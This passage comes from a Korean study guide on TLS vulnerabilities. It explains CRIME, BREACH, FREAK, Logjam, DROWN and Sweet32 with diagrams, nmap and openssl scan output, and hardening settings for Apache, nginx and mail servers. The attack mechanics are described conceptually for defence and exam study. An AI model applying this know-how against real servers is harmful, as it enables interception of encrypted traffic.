+<li>"서버와 클라이언트에서 SSL 3.0을 비활성화한다(Apache <code>SSLProtocol -all +TLSv1.2 +TLSv1.3</code>, nginx <code>ssl_protocols TLSv1.2 TLSv1.3;</code>). 재시도 하향을 막기 위해 TLS_FALLBACK_SCSV를 지원하는 라이브러리를 쓴다."</li>
+<li>원리 한 문장: "브라우저의 버전 재시도를 이용해 SSL 3.0으로 하향시킨 뒤, 패딩을 검사하지 않는 SSL 3.0 CBC의 특성을 패딩 오라클로 이용해 암호문을 바이트 단위로 복호하는 공격."</li>
+</ul>
+</div>
+
+<div class="trap"><strong>자주 틀리는 점</strong>
+<ul>
+<li>POODLE의 P는 Padding, O는 Oracle, D는 Downgraded다. "다운그레이드 + 패딩 오라클" 두 요소를 다 써야 한다.</li>
+<li>BEAST의 대책으로 예전에는 RC4(Rivest Cipher 4) 우선 사용이 권고되었지만, RC4는 그 뒤 자체 편향 때문에 TLS에서 금지되었다. 지금의 답은 "TLS 1.2 이상 + AEAD"다. 클라이언트 쪽에서는 브라우저가 레코드를 1바이트와 나머지로 나눠 보내는 1/n−1 분할(1/n−1 Record Splitting)로 IV 예측을 무력화했다.</li>
+<li>SCSV는 하향 <strong>재시도</strong>를 막는 장치이지 SSL 3.0을 끄는 것을 대신하지 않는다. SCSV를 모르는 옛 클라이언트가 처음부터 SSL 3.0으로 접속하면 막지 못한다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 8 -->
+<h2 id="s8">8. 압축·수출용 암호·교차 프로토콜: CRIME·FREAK·Logjam·DROWN·Sweet32</h2>
+
+<p><strong>정의.</strong> 이 절의 사례는 공통적으로 "<strong>남겨 둔 옛 기능</strong>"을 노린다. CRIME(CVE-2012-4929)은 TLS 압축이 만드는 길이 차이를, FREAK와 Logjam은 1990년대 수출 규제 때문에 만들어진 512비트 수출용 암호 스위트(Export Cipher Suite)를, DROWN(CVE-2016-0800)은 SSLv2를, Sweet32는 64비트 블록 암호(Block Cipher)를 노린다. 대응은 모두 그 기능을 끄는 것이다.</p>
+
+<p>FREAK·Logjam·DROWN을 읽으려면 TLS 1.2 핸드셰이크의 키 용어 셋을 알아야 한다. <strong>사전 마스터 비밀(Pre-Master Secret)</strong>은 양쪽이 처음 나눠 갖는 비밀 값이다. RSA 키 전송에서는 클라이언트가 이 값을 만들어 서버의 RSA 공개키(Public Key)로 암호화해 ClientKeyExchange 메시지로 보내고, DHE에서는 서버가 ServerKeyExchange로 보낸 DH 값과 클라이언트의 DH 값으로 양쪽이 각자 계산한다. 양쪽은 사전 마스터 비밀과 두 무작위 값으로 <strong>마스터 비밀(Master Secret)</strong>을 만들고, 거기서 세션 키를 뽑는다. 핸드셰이크 끝의 <strong>Finished</strong> 메시지는 마스터 비밀을 키로 삼아 지금까지 주고받은 핸드셰이크 메시지 전체를 요약한 값(일종의 MAC)이다. 중간자가 메시지를 바꿔치기했다면 양쪽이 계산한 값이 달라 여기서 들킨다. 거꾸로, 공격자가 사전 마스터 비밀을 알아내면 마스터 비밀도 계산할 수 있으므로 Finished까지 맞춰 보낼 수 있다. FREAK·Logjam이 핸드셰이크 무결성 검사를 통과하는 이유가 이것이다.</p>
+
+<h3>CRIME과 BREACH: 압축 길이가 새는 정보</h3>
+
+<figure class="fig">
+<svg viewBox="0 0 720 280" role="img" aria-labelledby="k19f16t" xmlns="http://www.w3.org/2000/svg"><title id="k19f16t">압축 길이로 비밀을 추측하는 원리</title>
+<text x="20" y="22" class="t-b">한 요청 안에 공격자가 넣은 추측 문자열과 비밀 쿠키가 함께 압축된다</text>
+<rect x="20" y="36" width="440" height="40" rx="4" class="bx-plain"/><text x="32" y="61" class="t-m t-sk">GET /sid=7k3<tspan class="t-b">a</tspan> … Cookie: sid=7k3q…</text>
+<rect x="470" y="36" width="230" height="40" rx="4" class="bx"/><text x="585" y="61" class="t-c t-sk">압축 후 길이 186</text>
+<rect x="20" y="84" width="440" height="40" rx="4" class="bx-plain"/><text x="32" y="109" class="t-m t-sk">GET /sid=7k3<tspan class="t-b">b</tspan> … Cookie: sid=7k3q…</text>
+<rect x="470" y="84" width="230" height="40" rx="4" class="bx"/><text x="585" y="109" class="t-c t-sk">압축 후 길이 186</text>
+<rect x="20" y="132" width="440" height="40" rx="4" class="bx-cipher"/><text x="32" y="157" class="t-m t-sk">GET /sid=7k3<tspan class="t-b">q</tspan> … Cookie: sid=7k3q…</text>
+<rect x="470" y="132" width="230" height="40" rx="4" class="bx-cipher"/><text x="585" y="157" class="t-c t-b">압축 후 길이 185</text>
+<rect x="20" y="190" width="680" height="72" rx="6" class="bx-note"/>
+<text x="360" y="212" class="t-c t-sk">압축기는 반복되는 문자열을 "앞의 몇 번째부터 몇 글자" 참조로 바꾼다</text>
+<text x="360" y="234" class="t-c t-sk">추측이 맞으면 일치 구간이 한 글자 길어져 결과가 짧아진다 → 암호문 길이만 보고 한 글자 확정</text>
+<text x="360" y="254" class="t-c t-s">(암호화는 길이를 숨기지 않는다)</text>
+</svg>
+<figcaption><b>그림 K19-16</b> 압축 오라클(Compression Oracle)의 원리(길이 값은 예시, 실제로는 허프만 부호 때문에 비트 단위로 달라지며 공격은 보정 기법을 쓴다). 공격자는 암호를 풀지 않고 암호문 길이만 본다.</figcaption>
+</figure>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>구분</th><th>CRIME</th><th>BREACH</th></tr></thead>
+<tbody>
+<tr><th>압축 위치</th><td>TLS 계층 압축(요청 헤더까지 압축)</td><td>HTTP 응답 본문 압축(gzip 등)</td></tr>
+<tr><th>노리는 비밀</th><td>요청의 쿠키</td><td>응답 본문의 CSRF 토큰(CSRF Token) 등</td></tr>
+<tr><th>조건</th><td>TLS 압축 사용</td><td>응답이 압축되고, 같은 응답에 공격자 입력이 반사되며, 비밀이 들어 있음</td></tr>
+<tr><th>대응</th><td>TLS 압축 끄기(Apache <code>SSLCompression off</code>). TLS 1.3은 압축이 없다</td><td>민감 응답 압축 끄기, 비밀 값 요청마다 마스킹, 반사 입력 분리</td></tr>
+</tbody>
+</table>
+</div>
+
+<h3>FREAK와 Logjam: 수출용 스위트로의 하향</h3>
+
+<figure class="fig">
+<svg viewBox="0 0 720 360" role="img" aria-labelledby="k19f17t" xmlns="http://www.w3.org/2000/svg"><title id="k19f17t">FREAK 공격 흐름</title><defs><marker id="k19f17a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="k19f17b" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="30" y="14" width="120" height="34" rx="6" class="bx-plain"/><text x="90" y="36" class="t-c t-b">클라이언트</text>
+<rect x="300" y="14" width="120" height="34" rx="6" class="bx-cipher"/><text x="360" y="36" class="t-c t-b">중간자</text>
+<rect x="570" y="14" width="120" height="34" rx="6" class="bx-plain"/><text x="630" y="36" class="t-c t-b">서버</text>
+<path d="M90 48 L90 304 M360 48 L360 304 M630 48 L630 304" class="ln-thin"/>
+<path d="M90 76 L352 76" class="ln" marker-end="url(#k19f17a)"/><text x="220" y="70" class="t-c t-s">ClientHello: RSA 스위트</text>
+<path d="M368 76 L622 76" class="ln-bad" marker-end="url(#k19f17b)"/><text x="495" y="70" class="t-c t-sb">RSA_EXPORT로 바꿔 전달</text>
+<path d="M630 116 L368 116" class="ln" marker-end="url(#k19f17a)"/><text x="495" y="110" class="t-c t-s">ServerHello: RSA_EXPORT</text>
+<path d="M352 116 L98 116" class="ln-bad" marker-end="url(#k19f17b)"/><text x="220" y="110" class="t-c t-sb">RSA로 되돌려 전달</text>
+<path d="M630 156 L98 156" class="ln" marker-end="url(#k19f17a)"/><text x="360" y="150" class="t-c t-s">ServerKeyExchange: 512비트 임시 RSA 공개키(서버 서명)</text>
+<rect x="30" y="168" width="230" height="40" rx="6" class="bx-cipher"/><text x="145" y="186" class="t-c t-sk">요청 안 한 512비트 키를</text><text x="145" y="202" class="t-c t-sk">받아들이는 구현 결함</text>
+<path d="M90 230 L622 230" class="ln" marker-end="url(#k19f17a)"/><text x="360" y="224" class="t-c t-s">ClientKeyExchange: 512비트 키로 암호화한 pre-master secret</text>
+<rect x="290" y="244" width="140" height="44" rx="6" class="bx-key"/><text x="360" y="262" class="t-c t-sk">512비트 소인수분해</text><text x="360" y="280" class="t-c t-s">→ pre-master 복원</text>
+<path d="M360 296 L98 296" class="ln-bad" marker-end="url(#k19f17b)"/><path d="M360 296 L622 296" class="ln-bad" marker-end="url(#k19f17b)"/>
+<text x="360" y="320" class="t-c t-sb">Finished 메시지까지 위조 → 대화 바꿔치기가 들키지 않음</text>
+<text x="360" y="342" class="t-c t-s">서버가 임시 수출용 키를 재시작 전까지 재사용해, 미리 인수분해해 둘 수 있었다</text>
+</svg>
+<figcaption><b>그림 K19-17</b> FREAK 흐름(단순화). 서버의 결함은 수출용 스위트를 켜 둔 것, 클라이언트의 결함은 자기가 고르지 않은 수출용 키를 받아들인 것이다. 마스터 비밀을 알면 Finished 검증도 통과시킬 수 있어 핸드셰이크 무결성 검사가 지켜 주지 못한다.</figcaption>
+</figure>
+
+<figure class="fig">
+<svg viewBox="0 0 720 250" role="img" aria-labelledby="k19f18t" xmlns="http://www.w3.org/2000/svg"><title id="k19f18t">FREAK와 Logjam의 비교</title>
+<rect x="20" y="20" width="160" height="40" rx="6" class="bx-note"/><text x="100" y="45" class="t-c t-b">구분</text>
+<rect x="190" y="20" width="250" height="40" rx="6" class="bx-note"/><text x="315" y="45" class="t-c t-b">FREAK</text>
+<rect x="450" y="20" width="250" height="40" rx="6" class="bx-note"/><text x="575" y="45" class="t-c t-b">Logjam</text>
+<rect x="20" y="68" width="160" height="40" rx="6" class="bx"/><text x="100" y="93" class="t-c">하향 대상</text>
+<rect x="190" y="68" width="250" height="40" rx="6" class="bx-cipher"/><text x="315" y="93" class="t-c t-sk">RSA_EXPORT(512비트 RSA)</text>
+<rect x="450" y="68" width="250" height="40" rx="6" class="bx-cipher"/><text x="575" y="93" class="t-c t-sk">DHE_EXPORT(512비트 DH)</text>
+<rect x="20" y="116" width="160" height="40" rx="6" class="bx"/><text x="100" y="141" class="t-c">깨는 문제</text>
+<rect x="190" y="116" width="250" height="40" rx="6" class="bx"/><text x="315" y="141" class="t-c t-sk">소인수분해</text>
+<rect x="450" y="116" width="250" height="40" rx="6" class="bx"/><text x="575" y="141" class="t-c t-sk">이산대수(흔한 소수는 사전 계산)</text>
+<rect x="20" y="164" width="160" height="40" rx="6" class="bx"/><text x="100" y="189" class="t-c">결함 위치</text>
+<rect x="190" y="164" width="250" height="40" rx="6" class="bx"/><text x="315" y="189" class="t-c t-sk">클라이언트 구현</text>
+<rect x="450" y="164" width="250" height="40" rx="6" class="bx"/><text x="575" y="189" class="t-c t-sk">TLS 규격(구별 불가)</text>
+<rect x="20" y="212" width="160" height="30" rx="6" class="bx-proc"/><text x="100" y="232" class="t-c">서버 조치</text>
+<rect x="190" y="212" width="250" height="30" rx="6" class="bx-proc"/><text x="315" y="232" class="t-c t-sk">EXPORT 스위트 제거</text>
+<rect x="450" y="212" width="250" height="30" rx="6" class="bx-proc"/><text x="575" y="232" class="t-c t-sk">EXPORT 제거, DH 2048비트↑, ECDHE</text>
+</svg>
+<figcaption><b>그림 K19-18</b> FREAK와 Logjam. Logjam에서 클라이언트는 수출용 DH 파라미터와 일반 DH 파라미터를 구별할 수 없다. 서버 서명이 파라미터는 덮지만 선택된 스위트는 덮지 않기 때문이다. 그래서 규격 결함으로 분류한다.</figcaption>
+</figure>
+
+<pre><code># openssl dhparam -out /etc/pki/tls/dhparams.pem 2048
+# (nginx)  ssl_dhparam /etc/pki/tls/dhparams.pem;
+# (Apache 2.4.8 이상 + OpenSSL 1.0.2 이상)  SSLOpenSSLConfCmd DHParameters "/etc/pki/tls/dhparams.pem"
+$ openssl s_client -connect www.example.com:443 -tls1_2 -cipher 'DHE' &lt;/dev/null 2>/dev/null | grep 'Server Temp Key'
+Server Temp Key: DH, 2048 bits</code></pre>
+<ul>
+<li><code>openssl dhparam … 2048</code>: 2048비트 DH 그룹(소수와 생성원[Generator])을 새로 만든다. 많은 서버가 같은 기본 1024비트 이하 소수를 공유하면 공격자가 그 소수 하나에 대한 사전 계산으로 여러 서버를 한꺼번에 노릴 수 있다.</li>
+<li><code>-tls1_2 -cipher 'DHE'</code>: TLS 1.2에서 DHE 스위트만 제시해 서버의 DH 그룹 크기를 확인한다. TLS 1.3은 <code>-cipher</code>의 영향을 받지 않으므로 버전을 1.2로 고정한다.</li>
+<li><code>Server Temp Key: DH, 2048 bits</code>: 양호. 1024 이하면 강화 대상, 512면 Logjam 취약이다. 서버가 DHE를 아예 쓰지 않으면 핸드셰이크가 실패하는데, ECDHE(Elliptic Curve Diffie-Hellman Ephemeral)만 쓰는 서버이므로 그것도 양호다.</li>
+<li>최신 OpenSSL 클라이언트는 EXPORT 스위트를 아예 갖고 있지 않아 <code>-cipher EXPORT</code>로 서버를 시험할 수 없다. 서버가 수출용 스위트를 받는지는 nmap의 ssl-enum-ciphers로 본다(9절).</li>
+</ul>
+
+<h3>DROWN: SSLv2가 TLS를 무너뜨린다</h3>
+
+<figure class="fig">
+<svg viewBox="0 0 720 300" role="img" aria-labelledby="k19f19t" xmlns="http://www.w3.org/2000/svg"><title id="k19f19t">DROWN의 교차 프로토콜 공격</title><defs><marker id="k19f19a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="k19f19b" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="20" y="30" width="150" height="60" rx="6" class="bx-plain"/><text x="95" y="56" class="t-c t-b">사용자</text><text x="95" y="76" class="t-c t-s">TLS 1.2, RSA 키 전송</text>
+<rect x="520" y="30" width="180" height="60" rx="6" class="bx-plain"/><text x="610" y="56" class="t-c t-b">웹 서버 A</text><text x="610" y="76" class="t-c t-s">TLS만 허용</text>
+<rect x="520" y="200" width="180" height="60" rx="6" class="bx-cipher"/><text x="610" y="226" class="t-c t-b">메일 서버 B</text><text x="610" y="246" class="t-c t-s">SSLv2 켜짐</text>
+<rect x="300" y="125" width="160" height="50" rx="6" class="bx-key"/><text x="380" y="146" class="t-c t-b">같은 RSA 키</text><text x="380" y="164" class="t-c t-s">(같은 인증서 공유)</text>
+<path d="M170 60 L518 60" class="ln" marker-end="url(#k19f19a)"/><text x="345" y="52" class="t-c t-s">암호화된 TLS 세션</text>
+<path d="M460 140 L560 92" class="ln-dash"/><path d="M460 160 L560 198" class="ln-dash"/>
+<rect x="20" y="170" width="200" height="90" rx="6" class="bx-cipher"/><text x="120" y="194" class="t-c t-b">공격자</text><text x="120" y="216" class="t-c t-s">① TLS 세션 다수 녹화</text><text x="120" y="236" class="t-c t-s">② B에 SSLv2 연결 반복</text>
+<path d="M95 92 L95 168" class="ln-bad-dash" marker-end="url(#k19f19b)"/><text x="105" y="128" class="t-sb">공격자가 녹화(도청)</text><text x="105" y="146" class="t-s">사용자가 보내는 것이 아님</text>
+<path d="M220 230 L518 230" class="ln-bad" marker-end="url(#k19f19b)"/><text x="370" y="222" class="t-c t-sb">녹화한 암호문을 변형해 질의</text>
+<text x="370" y="252" class="t-c t-s">B의 응답이 RSA 복호 오라클 역할</text>
+<text x="360" y="290" class="t-c t-s">결과: A와의 RSA 키 전송 TLS 세션의 pre-master secret 복원 → 세션 해독</text>
+</svg>
+<figcaption><b>그림 K19-19</b> DROWN(Decrypting RSA with Obsolete and Weakened eNcryption, 단순화). A가 SSLv2를 꺼도, 같은 키를 쓰는 B가 SSLv2를 켜 두면 A의 세션이 위험하다. 블라이헨바허 공격(Bleichenbacher's Attack, 서버가 복호한 값의 패딩 형식이 맞는지 알려 주는 반응을 이용해 RSA 암호문을 조금씩 푸는 공격)의 변형이다. 붉은 점선은 공격자가 사용자의 세션을 녹화하는 것을 뜻한다. ECDHE로 맺은 세션은 이 방법으로 풀리지 않는다.</figcaption>
+</figure>
+
+<pre><code>$ nmap -p 443,465 --script sslv2,sslv2-drown 192.0.2.30
+PORT    STATE SERVICE
+443/tcp open  https
+465/tcp open  smtps
+| sslv2:
+|   SSLv2 supported
+|   ciphers:
+|     …(생략)
+| sslv2-drown:
+|   ciphers:
+|     …(생략)
+|   vulns:
+|     CVE-2016-0800:
+|       title: OpenSSL: Cross-protocol attack on TLS using SSLv2 (DROWN)
+|       state: VULNERABLE
+|       …(생략)</code></pre>
+<ul>
+<li>443은 아무것도 출력되지 않았고(SSLv2 없음), <strong>465(SMTPS)</strong>에서 <code>SSLv2 supported</code>와 DROWN 취약이 나왔다. 웹만 점검하면 놓친다.</li>
+<li>조치: 메일 서버의 SSLv2·SSLv3을 끈다(Postfix <code>smtpd_tls_protocols = !SSLv2, !SSLv3</code>와 <code>smtpd_tls_mandatory_protocols = !SSLv2, !SSLv3</code>, Dovecot <code>ssl_min_protocol = TLSv1.2</code>). 서비스마다 다른 키를 쓰고, 웹 서버는 ECDHE 스위트를 우선한다. OpenSSL도 수정판(1.0.1s·1.0.2g 이상)으로 올린다.</li>
+</ul>
+
+<h3>Sweet32와 그 밖의 사례</h3>
+
+<p>Sweet32(CVE-2016-2183)는 블록이 64비트인 3DES(Triple DES; DES[Data Encryption Standard]를 세 번 적용)·Blowfish를 쓰는 긴 연결에서 생일 공격(Birthday Attack)으로 같은 암호문 블록이 두 번 나오기를 기다리는 공격이다. 블록이 n비트이면 약 2<sup>n/2</sup>블록 뒤에 충돌이 예상되므로, 64비트 블록은 2<sup>32</sup>블록 × 8바이트 = 2<sup>35</sup>바이트 = 32GiB만 보내면 충돌이 생긴다. CBC에서 Cᵢ = Cⱼ이면 Pᵢ ⊕ Pⱼ = Cᵢ₋₁ ⊕ Cⱼ₋₁이 드러나므로, 한쪽 평문을 알면 다른 쪽이 나온다. HTTP 연결 유지(Keep-alive)로 한 연결에 대량 요청을 실을 수 있어 현실적인 공격이 되었다. 128비트 블록인 AES(Advanced Encryption Standard)는 같은 계산에서 2<sup>64</sup>블록이라 해당되지 않는다.</p>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>사례</th><th>노린 것</th><th>점검에서 보이는 것</th><th>조치</th></tr></thead>
+<tbody>
+<tr><td>CRIME</td><td>TLS 압축</td><td>ssl-enum-ciphers의 <code>compressors: DEFLATE</code>, s_client의 <code>Compression:</code> 줄</td><td>TLS 압축 끄기</td></tr>
+<tr><td>FREAK</td><td>RSA_EXPORT</td><td>EXPORT가 들어간 스위트 이름</td><td>EXPORT 제거, 클라이언트 패치</td></tr>
+<tr><td>Logjam</td><td>DHE_EXPORT, 1024비트 이하 DH</td><td>(dh 512)·(dh 1024), ssl-dh-params 경고</td><td>EXPORT 제거, 2048비트 이상 DH, ECDHE 우선</td></tr>
+<tr><td>DROWN</td><td>SSLv2와 키 공유</td><td>SSLv2 항목, sslv2-drown 취약</td><td>모든 서비스에서 SSLv2 끄기, 키 분리</td></tr>
+<tr><td>Sweet32</td><td>64비트 블록(3DES)</td><td>3DES 스위트, SWEET32 경고</td><td>3DES 제거</td></tr>
+<tr><td>RC4 편향</td><td>RC4 키 흐름의 통계적 편향</td><td>RC4 스위트</td><td>RC4 제거(TLS에서 사용 금지)</td></tr>
+<tr><td>SSL 스트리핑(SSL Stripping)</td><td>HTTP→HTTPS 전환 순간</td><td>HSTS 헤더 없음</td><td>HSTS(HTTP Strict Transport Security), 사전 등록</td></tr>
+</tbody>
+</table>
+</div>
+
+<div class="trap"><strong>자주 틀리는 점</strong>
+<ul>
+<li>CRIME 대책은 "TLS 압축 끄기"이고, BREACH(Browser Reconnaissance and Exfiltration via Adaptive Compression of Hypertext)는 TLS 압축을 꺼도 남는다(HTTP 압축이므로). 둘을 섞지 않는다.</li>
+<li>FREAK는 RSA, Logjam은 DH. 둘 다 "수출용 512비트로 하향"이다. 대상 알고리즘으로 구분한다.</li>
+<li>DROWN은 "그 서버가 SSLv2를 켰는가"가 아니라 "그 <strong>키</strong>가 SSLv2로 노출되었는가"를 묻는다.</li>
+<li>Sweet32의 원인은 키 길이(3DES 112비트 안전성)가 아니라 <strong>블록 길이</strong>(64비트)다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 9 -->
+<h2 id="s9">9. TLS 취약점 일괄 점검과 조치</h2>
+
+<p><strong>정의.</strong> TLS 취약점 점검은 서버가 허용하는 프로토콜 버전·암호 스위트·압축·키 교환 파라미터와 라이브러리 결함 여부를 직접 접속해 확인하고, 각 사례의 조건과 대조해 판정하는 일이다. 출력 읽는 기본은 <a href="k08-vpn-tls-wireless.html#s8">CHAPTER 08의 8절</a>에 있으므로 여기서는 "출력 한 줄 → 사례 이름 → 고칠 지시자(Directive)"의 연결에 집중한다.</p>
+
+<pre><code>$ nmap -p 443 --script ssl-enum-ciphers 192.0.2.20
+PORT    STATE SERVICE
+443/tcp open  https
+| ssl-enum-ciphers:
+|   SSLv3:
+|     ciphers:
+|       TLS_RSA_WITH_AES_128_CBC_SHA (rsa 2048) - A
+|       TLS_RSA_WITH_3DES_EDE_CBC_SHA (rsa 2048) - C
+|     compressors:
+|       DEFLATE
+|       NULL
+|     cipher preference: client
+|     warnings: …(생략)
+|   TLSv1.2:
+|     ciphers:
+|       TLS_ECDHE_RSA_WITH_AES_128_GCM_SHA256 (secp256r1) - A
+|       TLS_DHE_RSA_WITH_AES_128_GCM_SHA256 (dh 1024) - A
+|       TLS_RSA_WITH_RC4_128_SHA (rsa 2048) - C
+|     compressors:
+|       DEFLATE
+|       NULL
+|     cipher preference: client
+|_  least strength: C</code></pre>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>출력 줄</th><th>해당 사례</th><th>판정</th><th>조치(Apache 지시자)</th></tr></thead>
+<tbody>
+<tr><td><code>SSLv3:</code> 항목 존재</td><td>POODLE</td><td>취약</td><td><code>SSLProtocol -all +TLSv1.2 +TLSv1.3</code></td></tr>
+<tr><td><code>compressors: DEFLATE</code></td><td>CRIME</td><td>취약</td><td><code>SSLCompression off</code></td></tr>
+<tr><td><code>3DES_EDE_CBC</code></td><td>Sweet32</td><td>취약</td><td><code>SSLCipherSuite</code>에서 3DES 제외</td></tr>
+<tr><td><code>RC4_128</code></td><td>RC4 편향</td><td>취약</td><td><code>SSLCipherSuite</code>에서 RC4 제외</td></tr>
+<tr><td><code>(dh 1024)</code></td><td>Logjam 계열(약한 DH)</td><td>강화 필요</td><td><code>SSLOpenSSLConfCmd DHParameters</code>로 2048비트 그룹, 또는 DHE 제외</td></tr>
+<tr><td><code>TLS_RSA_WITH_…</code>(rsa 2048)</td><td>PFS 없음, DROWN·ROBOT(Return Of Bleichenbacher's Oracle Threat) 같은 RSA 복호 오라클 공격의 표적</td><td>권고 위반</td><td>ECDHE 스위트만 허용</td></tr>
+<tr><td><code>cipher preference: client</code></td><td>약한 스위트가 선택될 여지</td><td>권고 위반</td><td><code>SSLHonorCipherOrder on</code></td></tr>
+</tbody>
+</table>
+</div>
+
+<p>등급(<code>- A</code>, <code>- C</code>)은 스크립트가 스위트마다 매긴 값이고 판정 규칙은 스크립트 판에 따라 다를 수 있다. 등급보다 <strong>버전 항목·스위트 이름·압축</strong>을 근거로 쓴다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 340" role="img" aria-labelledby="k19f20t" xmlns="http://www.w3.org/2000/svg"><title id="k19f20t">TLS 점검 도구와 사례의 대응표</title>
+<rect x="20" y="16" width="220" height="34" rx="6" class="bx-note"/><text x="130" y="38" class="t-c t-b">점검 명령</text>
+<rect x="250" y="16" width="200" height="34" rx="6" class="bx-note"/><text x="350" y="38" class="t-c t-b">출력에서 볼 것</text>
+<rect x="460" y="16" width="240" height="34" rx="6" class="bx-note"/><text x="580" y="38" class="t-c t-b">사례</text>
+<rect x="20" y="58" width="220" height="34" rx="5" class="bx"/><text x="130" y="80" class="t-c t-m t-sk">ssl-enum-ciphers</text>
+<rect x="250" y="58" width="200" height="34" rx="5" class="bx"/><text x="350" y="80" class="t-c t-sk">버전 항목, 스위트, 압축</text>
+<rect x="460" y="58" width="240" height="34" rx="5" class="bx-cipher"/><text x="580" y="80" class="t-c t-sk">POODLE·BEAST·CRIME·Sweet32</text>
+<rect x="20" y="100" width="220" height="34" rx="5" class="bx"/><text x="130" y="122" class="t-c t-m t-sk">ssl-heartbleed</text>
+<rect x="250" y="100" width="200" height="34" rx="5" class="bx"/><text x="350" y="122" class="t-c t-sk">State: VULNERABLE</text>
+<rect x="460" y="100" width="240" height="34" rx="5" class="bx-cipher"/><text x="580" y="122" class="t-c t-sk">Heartbleed</text>
+<rect x="20" y="142" width="220" height="34" rx="5" class="bx"/><text x="130" y="164" class="t-c t-m t-sk">ssl-poodle</text>
+<rect x="250" y="142" width="200" height="34" rx="5" class="bx"/><text x="350" y="164" class="t-c t-sk">State: VULNERABLE</text>
+<rect x="460" y="142" width="240" height="34" rx="5" class="bx-cipher"/><text x="580" y="164" class="t-c t-sk">POODLE</text>
+<rect x="20" y="184" width="220" height="34" rx="5" class="bx"/><text x="130" y="206" class="t-c t-m t-sk">ssl-dh-params</text>
+<rect x="250" y="184" width="200" height="34" rx="5" class="bx"/><text x="350" y="206" class="t-c t-sk">DH 그룹 크기 경고</text>
+<rect x="460" y="184" width="240" height="34" rx="5" class="bx-cipher"/><text x="580" y="206" class="t-c t-sk">Logjam</text>
+<rect x="20" y="226" width="220" height="34" rx="5" class="bx"/><text x="130" y="248" class="t-c t-m t-sk">sslv2, sslv2-drown</text>
+<rect x="250" y="226" width="200" height="34" rx="5" class="bx"/><text x="350" y="248" class="t-c t-sk">SSLv2 supported</text>
+<rect x="460" y="226" width="240" height="34" rx="5" class="bx-cipher"/><text x="580" y="248" class="t-c t-sk">DROWN</text>
+<rect x="20" y="268" width="220" height="34" rx="5" class="bx"/><text x="130" y="290" class="t-c t-m t-sk">s_client -fallback_scsv</text>
+<rect x="250" y="268" width="200" height="34" rx="5" class="bx"/><text x="350" y="290" class="t-c t-sk">alert number 86</text>
+<rect x="460" y="268" width="240" height="34" rx="5" class="bx-proc"/><text x="580" y="290" class="t-c t-sk">하향 방지 동작(양호)</text>
+<text x="360" y="328" class="t-c t-s">nmap 스크립트는 --script 이름1,이름2로 한 번에 돌린다. 메일·VPN 포트도 함께 본다</text>
+</svg>
+<figcaption><b>그림 K19-20</b> 점검 명령과 사례의 대응. 스크립트 이름은 nmap에 들어 있는 NSE(Nmap Scripting Engine) 스크립트다.</figcaption>
+</figure>
+
+<h3>설정 고치기: 전과 후</h3>
+
+<pre><code># 점검 전(취약)
+SSLProtocol all -SSLv2
+SSLCipherSuite ALL:!aNULL:!eNULL
+SSLCompression on
+
+# 조치 후
+SSLProtocol -all +TLSv1.2 +TLSv1.3
+SSLCipherSuite ECDHE-ECDSA-AES128-GCM-SHA256:ECDHE-RSA-AES128-GCM-SHA256:ECDHE-ECDSA-AES256-GCM-SHA384:ECDHE-RSA-AES256-GCM-SHA384
+SSLHonorCipherOrder on
+SSLCompression off
+Header always set Strict-Transport-Security "max-age=31536000; includeSubDomains"</code></pre>
+<ul>
+<li><code>SSLProtocol all -SSLv2</code> → <code>-all +TLSv1.2 +TLSv1.3</code>: SSL 3.0과 TLS 1.0·1.1을 끈다. POODLE·BEAST 차단. SSLv2는 아파치 2.4에서 이미 지원하지 않는다.</li>
+<li><code>ALL:!aNULL:!eNULL</code> → ECDHE + AES-GCM(Galois/Counter Mode) 목록: 익명·무암호만 뺀 "나머지 전부"에서 PFS + AEAD만 허용으로 바꾼다. EXPORT·RC4·3DES·DHE·RSA 키 전송이 모두 빠진다. FREAK·Logjam·Sweet32·RC4 대응이고, DROWN류 RSA 복호 오라클로 과거 세션이 풀리는 위험도 줄인다.</li>
+<li><code>SSLCompression on</code> → <code>off</code>: CRIME 차단.</li>
+<li>Heartbleed는 이 설정으로 막히지 않는다. 라이브러리 패치가 따로 필요하다.</li>
+</ul>
+
+<pre><code># nginx 같은 조치
+ssl_protocols TLSv1.2 TLSv1.3;
+ssl_ciphers ECDHE-ECDSA-AES128-GCM-SHA256:ECDHE-RSA-AES128-GCM-SHA256:ECDHE-ECDSA-AES256-GCM-SHA384:ECDHE-RSA-AES256-GCM-SHA384;
+ssl_prefer_server_ciphers on;
+ssl_dhparam /etc/pki/tls/dhparams.pem;     # DHE를 남겨 둘 때만 필요</code></pre>
+
+<div class="tip"><strong>답안 쓰는 법 — 점검 결과 표 문제</strong>
+<ul>
+<li>행마다 "출력 줄 인용 → 사례 이름 → 고칠 지시자"를 쓴다. 예: "<code>SSLv3:</code> 항목이 있으므로 SSL 3.0 허용 → POODLE에 취약 → <code>SSLProtocol -all +TLSv1.2 +TLSv1.3</code>."</li>
+<li>라이브러리 결함(Heartbleed)과 설정 결함(나머지)을 구분해 "설정 변경 + 라이브러리 업데이트 + 재시작"을 함께 쓴다.</li>
+</ul>
+</div>
+
+<div class="trap"><strong>자주 틀리는 점</strong>
+<ul>
+<li>ssl-enum-ciphers 출력에 <code>SSLv2</code> 항목이 없다고 DROWN 안전이라 단정하지 않는다. 같은 키를 쓰는 다른 포트·서버를 본다.</li>
+<li>TLS 1.3 스위트(<code>TLS_AES_128_GCM_SHA256</code> 등)는 <code>SSLCipherSuite</code>·<code>ssl_ciphers</code>의 기본 목록으로 정하지 않는다. TLS 1.2 목록을 아무리 좁혀도 TLS 1.3 스위트는 그대로 남는다(그리고 그것이 정상이다).</li>
+</ul>
+</div>
+
+<!-- ====================================================== 10 -->
